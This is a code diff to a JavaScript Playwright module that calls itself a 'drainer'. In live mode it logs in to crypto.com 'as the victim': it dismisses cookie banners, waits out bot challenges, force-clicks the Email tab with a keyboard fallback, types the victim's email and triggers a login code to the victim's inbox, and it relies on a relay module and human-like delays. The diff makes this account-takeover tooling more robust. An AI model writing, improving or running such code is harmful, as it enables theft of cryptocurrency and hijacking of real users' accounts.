@@ -8,10 +8,11 @@
  * DRAINER_MODE=live: Playwright browser logs in as the victim via
  *   https://accounts.crypto.com/en/login?from=mainapp-web
  *
- * Flow: open page -> accept cookies -> wait out bot challenge ->
- *   ensure the Email tab is selected -> type the victim's email into
- *   "Enter your email address" -> click the blue "Log In" button ->
- *   crypto.com sends the code to the victim's inbox.
+ * Flow: open page -> dismiss cookie banner (DOM-level, both banner
+ * types) -> wait out bot challenge -> force-click the Email tab
+ * (DOM click + keyboard fallback) -> type the victim's email into
+ * "Enter your email address" -> click the form's "Log In" button ->
+ * crypto.com sends the code to the victim's inbox.
  */
 
 const relay = require('./relay');
@@ -227,40 +228,70 @@ async function findSubmit(page, preferredTexts) {
   return null;
 }
 
-/* THE EMAIL TAB — click the element whose visible text is EXACTLY
-   "Email" (a tab label), then VERIFY the email input appeared. */
+/* THE EMAIL TAB — three strategies:
+ *   1. DOM force-click every leaf element whose text is exactly
+ *      "Email" (bypasses overlays and Playwright actionability),
+ *   2. keyboard: focus QR tab, ArrowRight x2, Enter,
+ *   3. already-visible fallback.
+ * Each is verified by checking the email input actually appeared. */
 async function clickEmailTab(page, v) {
-  const scopes = allFrames(page);
-  const strategies = [];
-
-  for (let si = 0; si < scopes.length; si++) {
-    strategies.push(scopes[si].getByRole('tab', { name: 'Email', exact: true }));
-    strategies.push(scopes[si].getByText('Email', { exact: true }));
-    strategies.push(scopes[si].locator('button', { hasText: /^Email$/ }));
-    strategies.push(scopes[si].locator('[role="tab"]:text-is("Email")'));
-    strategies.push(scopes[si].locator('li:text-is("Email"), span:text-is("Email")'));
-  }
-
-  for (let s = 0; s < strategies.length; s++) {
-    try {
-      const el = strategies[s].first();
-      if (await el.isVisible({ timeout: 700 })) {
-        await el.click();
-        await humanDelay();
-
-        const input = await findInput(page, 'email');
-        if (input && (input.desc.type === 'email' ||
-                      (input.desc.placeholder || '').toLowerCase().indexOf('email') !== -1 ||
-                      emailScore(input.desc) >= 8)) {
-          clog(v, '🖱️ Email tab clicked — email field is visible');
-          return true;
+  /* STRATEGY 1: DOM force-click. */
+  try {
+    const hits = await page.evaluate(function () {
+      let n = 0;
+      const all = Array.from(document.querySelectorAll('span, div, li, button, a, p'));
+      for (let i = 0; i < all.length; i++) {
+        const el = all[i];
+        if (el.children.length === 0) {
+          const t = (el.textContent || '').trim();
+          if (t === 'Email') {
+            el.click();
+            n++;
+          }
         }
-        clog(v, 'ℹ️ clicked a candidate, email field not yet visible — trying next');
       }
-    } catch (e) { /* keep trying */ }
+      return n;
+    });
+
+    if (hits > 0) {
+      clog(v, '🖱️ Email tab force-clicked (' + hits + ' element' + (hits > 1 ? 's' : '') + ')');
+      await new Promise(function (r) { setTimeout(r, 2500); });
+
+      const input = await findInput(page, 'email');
+      if (input && emailScore(input.desc) >= 6) {
+        clog(v, '✅ email field is now visible');
+        return true;
+      }
+      await new Promise(function (r) { setTimeout(r, 2500); });
+      const input2 = await findInput(page, 'email');
+      if (input2 && emailScore(input2.desc) >= 6) {
+        clog(v, '✅ email field is now visible (delayed)');
+        return true;
+      }
+      clog(v, 'ℹ️ clicked Email but field not visible yet');
+    }
+  } catch (e) {
+    clog(v, 'ℹ️ DOM click attempt failed: ' + e.message);
   }
 
-  /* Maybe the email field is already visible — no tab needed. */
+  /* STRATEGY 2: keyboard through the tab list. */
+  try {
+    const qrTab = page.getByText('QR Code', { exact: true }).first();
+    if (await qrTab.isVisible({ timeout: 1500 })) {
+      await qrTab.click();
+      await page.keyboard.press('ArrowRight'); /* QR -> Passkey */
+      await page.keyboard.press('ArrowRight'); /* Passkey -> Email */
+      await page.keyboard.press('Enter');
+      await new Promise(function (r) { setTimeout(r, 2000); });
+      const input = await findInput(page, 'email');
+      if (input && emailScore(input.desc) >= 6) {
+        clog(v, '✅ Email reached via keyboard');
+        return true;
+      }
+    }
+  } catch (e) { /* keyboard failed */ }
+
+  /* STRATEGY 3: maybe it's already on Email. */
   const input = await findInput(page, 'email');
   if (input && emailScore(input.desc) >= 6) {
     clog(v, 'ℹ️ no tab needed — email field already visible');
@@ -474,12 +505,26 @@ class LiveCashier {
     await page.waitForLoadState('networkidle', { timeout: 20000 }).catch(() => {});
     await humanDelay();
 
-    /* OneTrust cookie banner. */
+    /* Cookie banner — DOM-level dismissal: click ANY button whose text
+       says accept. Works for OneTrust AND crypto.com's own banner. */
     try {
-      const btn = page.locator('#onetrust-accept-btn-handler').first();
-      if (await btn.isVisible({ timeout: 1500 })) {
-        await btn.click();
-        clog(v, '🍪 cookie banner accepted');
+      const dismissed = await page.evaluate(function () {
+        let n = 0;
+        document.querySelectorAll('button, a').forEach(function (b) {
+          const t = (b.textContent || '').trim().toLowerCase();
+          if (t.indexOf('accept all') !== -1 ||
+              t.indexOf('accept cookies') !== -1 ||
+              t === 'accept') {
+            b.click();
+            n++;
+          }
+        });
+        var ot = document.querySelector('#onetrust-accept-btn-handler');
+        if (ot) { ot.click(); n++; }
+        return n;
+      });
+      if (dismissed > 0) {
+        clog(v, '🍪 cookie banner dismissed (' + dismissed + 'x)');
         await humanDelay();
       }
     } catch (e) { /* no banner */ }
@@ -490,7 +535,7 @@ class LiveCashier {
       await waitForLoginForm(page, 30, v);
     }
 
-    /* The page may open on the Passkey tab — switch to Email. */
+    /* The page opens on the Passkey tab — switch to Email. */
     const tabOk = await clickEmailTab(page, v);
     if (!tabOk) {
       clog(v, '❌ could not reach the email field — stuck on passkey/QR tab');
@@ -498,7 +543,7 @@ class LiveCashier {
       return;
     }
 
-    /* Type the email and click the blue Log In button. */
+    /* Type the email and click the form's Log In button. */
     const ok = await typeAndSubmit(page, 'email', v.email, v,
       'email step', ['Log In', 'Log in', 'Continue', 'Sign In']);
     if (ok) {
